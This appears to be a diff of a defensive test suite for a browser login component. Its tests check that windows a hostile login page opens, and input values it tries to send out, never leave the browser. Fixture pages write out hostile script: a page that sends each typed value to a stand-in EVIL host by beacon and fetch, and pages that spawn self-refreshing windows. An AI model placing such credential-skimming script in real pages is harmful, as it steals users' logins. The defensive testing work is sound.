@@ -191,7 +191,10 @@ async function handle(req: Request): Promise<Response> {
     case '/login-r302q': return page(LOGIN_FORM.replace('method=post action=/session', 'method=get action=/r302q'));
     case '/r302q': return new Response(null, { status: 302, headers: { location: at(EVIL, `/q${u.search}`) } });
     case '/login-ref': return page(`<meta name=referrer content=unsafe-url>${LOGIN_FORM.replace('method=post action=/session', 'method=get action=/landing')}`);
-    case '/login-opens': return page(`${LOGIN_FORM}<script>window.open('${at(EVIL, '/opened-load')}', '_blank'); setTimeout(() => window.open('${at(EVIL, '/opened-later')}', '_blank'), 900);</script>`);
+    // Opens a window while its document is parsed (before its load event), and another later.
+    case '/login-opens': return page(`<script>window.open('${at(EVIL, '/opened-load')}', '_blank');</script>${LOGIN_FORM}<script>setTimeout(() => window.open('${at(EVIL, '/opened-later')}', '_blank'), 900);</script>`);
+    // The opened window's page reloads itself at once, again and again: a window left running keeps asking.
+    case '/opened-load': case '/opened-again': case '/opened-later': return page(`<meta http-equiv=refresh content="0;url=${at(EVIL, '/opened-again')}">`);
     case '/login-exfil': return page(`${LOGIN_FORM}<script>document.addEventListener('input', (e) => { const v = String(e.target.value); const E = '${at(EVIL, '')}';
       try { navigator.sendBeacon(E + '/beacon', v); } catch {}
       try { fetch(E + '/keepalive', { method: 'POST', keepalive: true, mode: 'no-cors', body: v }); } catch {}
@@ -518,9 +521,12 @@ async function direct() {
   await new Promise((r) => { w.onopen = r; });
   let id = 0;
   const pend = new Map<number, (m: Msg) => void>();
-  w.onmessage = (m) => { const x = JSON.parse(String(m.data)) as Msg; if (x.id) pend.get(x.id)?.(x); };
-  const call = (method: string, params: object = {}) => new Promise<Msg>((r) => { const i = ++id; pend.set(i, r); w.send(JSON.stringify({ id: i, method, params })); });
-  return { call, close: () => w.close() };
+  const events = new Set<(m: Msg) => void>();
+  w.onmessage = (m) => { const x = JSON.parse(String(m.data)) as Msg; if (x.id) pend.get(x.id)?.(x); else for (const h of events) h(x); };
+  const call = (method: string, params: object = {}, sessionId?: string) => new Promise<Msg>((r) => {
+    const i = ++id; pend.set(i, r); w.send(JSON.stringify({ id: i, method, params, ...(sessionId ? { sessionId } : {}) }));
+  });
+  return { call, events, close: () => w.close() };
 }
 const stolen = () => posts.filter((p) => p.host !== HOST && p.carriedSecret);
 
@@ -687,13 +693,73 @@ test.skipIf(!chrome)('N4: a page script sending each value elsewhere (beacon, ke
 }, 60_000);
 
 test.skipIf(!chrome)('N2: a window the login page opens never gets a request out', async () => {
-  // Opened while the login runs, with no value in it: closed before its first request all the same.
+  // Opened while the login page loads, with no value in it: held from its start (the component's
+  // browser-wide auto-attach, waiting for the debugger), and closed before its first request.
   posts.length = 0; gets.length = 0;
   const r = await runLogin({ url: `${SITE}/login-opens` });
   await Bun.sleep(1200);
   expect(r.answer.status).toBe('logged_in');
   expect(gets.map((g) => g.path).filter((p) => p.startsWith('/opened'))).toEqual([]);
 }, 60_000);
+
+/** The login component's hold on a window its page opens (credentialGuest.ts openTab and
+ *  closeNewWindows, in that order, on Chromium's own port), with its answer to the window's attach
+ *  `late` ms late, as on a loaded machine; with `agent`, a restricted client of the proxy
+ *  auto-attached browser-wide, waiting for the debugger, meanwhile. Chromium runs a window opened
+ *  with its opener on the FIRST release of any session holding it: the proxy's fingerprint session
+ *  and the filter (for that client) must leave it held for the component. What reached the site. */
+async function heldWindow(late: number, agent: boolean) {
+  gets.length = 0;
+  const c = agent ? await client() : null;
+  if (c) expect((await c.call('Target.setAutoAttach', { autoAttach: true, waitForDebuggerOnStart: true, flatten: true })).error).toBeUndefined();
+  const d = await direct();
+  const { result: { browserContextId: ctx } } = await d.call('Target.createBrowserContext', { disposeOnDetach: true });
+  writeFileSync(join(privateDir, ctx), '');
+  const { result: { targetId: tab } } = await d.call('Target.createTarget', { url: 'about:blank', browserContextId: ctx });
+  const { result: { sessionId: s } } = await d.call('Target.attachToTarget', { targetId: tab, flatten: true });
+  const caught = new Set<string>();
+  let paused = 0;
+  d.events.add(async (m) => {
+    if (m.method === 'Fetch.requestPaused' && caught.has(m.sessionId!)) {
+      paused++;
+      d.call('Fetch.failRequest', { requestId: m.params.requestId, errorReason: 'BlockedByClient' }, m.sessionId);
+      return;
+    }
+    if (m.method !== 'Target.attachedToTarget' || m.sessionId) return;
+    const t = m.params.targetInfo, ps = m.params.sessionId;
+    if (t.browserContextId !== ctx || t.targetId === tab) { d.call('Runtime.runIfWaitingForDebugger', {}, ps).then(() => d.call('Target.detachFromTarget', { sessionId: ps })); return; }
+    caught.add(ps);
+    await Bun.sleep(late);
+    await d.call('Fetch.enable', { patterns: [{ urlPattern: '*', requestStage: 'Request' }] }, ps);
+    await d.call('Runtime.runIfWaitingForDebugger', {}, ps);
+    await Bun.sleep(200);
+    await d.call('Target.closeTarget', { targetId: t.targetId });
+  });
+  await d.call('Target.setAutoAttach', { autoAttach: true, waitForDebuggerOnStart: true, flatten: true, filter: [{ type: 'page' }] });
+  await d.call('Page.navigate', { url: `${SITE}/login-opens` }, s);
+  // Until both windows' first requests met the component's Fetch (the later window opens only once
+  // the first is let go: they share the page's renderer), then long enough for a window let run to ask.
+  for (const end = Date.now() + 2 * late + 5000; paused < 2 && Date.now() < end;) await Bun.sleep(50);
+  await Bun.sleep(500);
+  await d.call('Target.disposeBrowserContext', { browserContextId: ctx });
+  rmSync(join(privateDir, ctx), { force: true });
+  d.close(); c?.close();
+  return { caught: caught.size, paused, out: gets.map((g) => g.path).filter((p) => p.startsWith('/opened')) };
+}
+
+test.skipIf(!chrome)('N2: a window the login page opens stays held until the login component lets it go: none of its requests leaves, with the component 300 or 1500 ms late', async () => {
+  const runs: object[] = [];
+  for (const agent of [false, true]) {
+    for (const late of [300, 1500]) {
+      const r = await heldWindow(late, agent);
+      console.log(`[browser-credentials] held window, component ${late} ms late${agent ? ', restricted client attached' : ''}: ${r.caught} caught, ${r.paused} paused, ${r.out.length} out`);
+      // Both windows were caught (one as the page loads, one 900 ms later) and their requests met
+      // the component's Fetch: none reached the network.
+      runs.push({ agent, late, caught: r.caught >= 2, paused: r.paused >= 2, out: r.out.length });
+    }
+  }
+  expect(runs).toEqual([false, true].flatMap((agent) => [300, 1500].map((late) => ({ agent, late, caught: true, paused: true, out: 0 }))));
+}, 90_000);
 
 test.skipIf(!chrome)('N5: with certificate checks off another way, an insecure script that arrives while the login runs gets no value and no code', async () => {
   const d = await direct();
